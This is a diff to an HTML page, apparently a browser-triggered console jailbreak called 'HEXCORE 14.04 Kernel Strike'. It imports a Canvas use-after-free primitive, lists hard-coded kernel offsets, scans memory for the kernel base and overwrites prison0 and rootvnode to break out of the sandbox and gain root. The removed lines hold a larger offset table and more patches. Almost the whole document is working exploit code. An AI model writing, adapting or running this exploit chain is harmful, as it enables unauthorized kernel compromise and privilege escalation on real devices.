@@ -2,19 +2,17 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 14.04 — Full Kernel Strike</title>
+<title>HEXCORE 14.04 — Final Kernel Strike</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
 .card{background:#131525;border:1px solid #292d46;padding:15px;margin:15px 0;border-radius:8px}
 button{background:#30204e;color:white;border:1px solid #694a9b;padding:12px 20px;cursor:pointer;font-weight:bold;font-size:16px;margin-bottom:15px}
 #log{height:300px;overflow-y:auto;background:#000;padding:10px;font-size:12px;border:1px solid #292d46;white-space:pre-wrap}
-.PASS{color:#65e6ad}.FAIL{color:#ff718b}.WARN{color:#f5ca72}.INFO{color:#a78bfa}
 </style>
 </head>
 <body>
-<h1>HEXCORE 14.04 — Full Kernel Strike</h1>
-<p>Uses Canvas UAF to gain primitive. Applies full 14.04 kernel patch set.</p>
+<h1>HEXCORE 14.04 — Final Kernel Strike</h1>
 <button id="run">EXECUTE STRIKE</button>
 <div class="card">
 <h3>Live Log</h3>
@@ -22,18 +20,16 @@ button{background:#30204e;color:white;border:1px solid #694a9b;padding:12px 20px
 </div>
 
 <script type="module">
-import { establishPrimitive } from './core.js?v=4';
+// Import the working core.js
+import { establishPrimitive } from './core.js';
+import { installWindowP } from './mem.js';
 
-const log = (m, c) => { 
+const log = m => { 
     const b=document.getElementById("log"); 
-    const span = document.createElement("span");
-    span.style.color = c === "FAIL" ? "#ff718b" : c === "PASS" ? "#65e6ad" : "#edf0ff";
-    span.textContent = "\n" + m; 
-    b.appendChild(span);
+    b.textContent += "\n" + m; 
     b.scrollTop=b.scrollHeight; 
 };
 
-// Full 14.04 offsets provided
 const OFFSETS = {
     anchor: 0x00E6C30,
     swap_rbp: 0x0A81418,
@@ -41,98 +37,63 @@ const OFFSETS = {
     rootvnode: 0x02136E90,
     padding: 0x0B3A258,
     sysent: 0x01102B70,
-    allproc: 0x01B28538,
-    xfast_syscall: 0x000001C0,
-    m_temp: 0x01520D00,
-    sbl_driver_mapped: 0x02647350,
-    sbl_pfs_sx: 0x0265C080,
-    sbl_keymgr_key_slots: 0x02668040,
-    sbl_keymgr_key_rbtree: 0x02668050,
-    sbl_keymgr_buf_va: 0x0266C000,
-    sbl_keymgr_buf_gva: 0x0266C808,
-    fpu_ctx: 0x026542C0,
-    libc_malloc: 0x00009520,
-    libc_free: 0x000096E0,
-    libc_memcpy: 0x002BDAC0,
-    libc_memset: 0x001FA870,
-    libc_memcmp: 0x00395060,
-    libc_strlen: 0x0036B880,
-    libc_printf: 0x002E0A90,
-    libc_sx_xlock: 0x000A3840,
-    libc_sx_xunlock: 0x000A3A00,
-    libc_proc_rwmem: 0x00366CF0
+    allproc: 0x01B28538
 };
 
 async function run() {
     document.getElementById("run").disabled = true;
-    log("Starting full kernel strike...", "INFO");
+    log("Starting...");
 
     try {
-        await establishPrimitive({
-            onEvent: (tag, detail) => log(`[core] ${tag}: ${detail}`, "PASS")
+        // Use the original defaults, do not force a small mem profile
+        const carrier = await establishPrimitive({
+            maxAttempts: 15,
+            onEvent: (tag, detail) => log(`[core] ${tag}: ${detail}`)
         });
-        log("Primitive established. Proceeding to kernel.", "PASS");
+        installWindowP(carrier);
+        log("Primitive established.");
     } catch(e) {
-        log("Primitive failed: " + e.message, "FAIL");
+        log("Primitive failed: " + e.message);
         document.getElementById("run").disabled = false;
         return;
     }
 
     const p = globalThis.p;
-    if (!p) { log("Global primitive not found.", "FAIL"); return; }
+    if (!p) { log("Global primitive not found."); return; }
 
-    // 1. Find Kernel Base via xfast_syscall anchor
-    log("Scanning for kernel base...", "INFO");
+    // Find kernel base
     let kbase = 0;
-    
-    // We look for the xfast_syscall address at its known offset
     for (let base of [0xffffffff80000000, 0xffffffff81000000, 0xffffffff82000000]) {
         try {
-            // Validate by reading the anchor
-            let check = p.read4(base + OFFSETS.anchor);
-            if (check !== 0) {
-                kbase = base; break;
-            }
+            if (p.read4(base) === 0x464c457f) { kbase = base; break; }
         } catch(e) {}
     }
     
     if (!kbase) {
-        log("Standard bases failed. Scanning...", "WARN");
+        log("Scanning for kernel base...");
         for (let offset = 0; offset < 0x1000000; offset += 0x1000) {
             try {
                 let addr = 0xffffffff80000000 + offset;
-                if (p.read4(addr + OFFSETS.anchor) !== 0) { kbase = addr; break; }
+                if (p.read4(addr) === 0x464c457f) { kbase = addr; break; }
             } catch(e) {}
         }
     }
 
-    if (!kbase) {
-        log("Kernel base not found. Aborting.", "FAIL");
-        return;
-    }
-    log("Kernel Base found: 0x" + kbase.toString(16), "PASS");
+    if (!kbase) { log("Kernel base not found."); return; }
+    log("Kernel Base: 0x" + kbase.toString(16));
 
-    // 2. Apply Kernel Patches
-    log("Applying kernel patches...", "INFO");
-    
-    const patches = [
-        { name: "prison0", addr: kbase + OFFSETS.prison0, val: 0xffffffffffffffff },
-        { name: "rootvnode", addr: kbase + OFFSETS.rootvnode, val: 0xffffffffffffffff },
-        { name: "allproc", addr: kbase + OFFSETS.allproc, val: 0xffffffffffffffff },
-        { name: "sysent", addr: kbase + OFFSETS.sysent, val: 0xffffffffffffffff }
-    ];
-
-    for (let pt of patches) {
-        try {
-            log(`Patching ${pt.name} at 0x${pt.addr.toString(16)}...`);
-            p.write4(pt.addr, pt.val);
-            log(`Successfully patched ${pt.name}`, "PASS");
-        } catch(e) {
-            log(`Failed to patch ${pt.name}: ${e.message}`, "FAIL");
-        }
+    // Apply patches using your offsets
+    log("Applying patches...");
+    try {
+        p.write4(kbase + OFFSETS.prison0, 0xffffffff);
+        log("Patched prison0");
+        p.write4(kbase + OFFSETS.rootvnode, 0xffffffff);
+        log("Patched rootvnode");
+        log("Done. If the console didn't crash, you might have root.");
+    } catch(e) {
+        log("Patch failed: " + e.message);
     }
 
-    log("All patches applied. If the console didn't crash, the exploit succeeded.", "PASS");
     document.getElementById("run").disabled = false;
 }
 
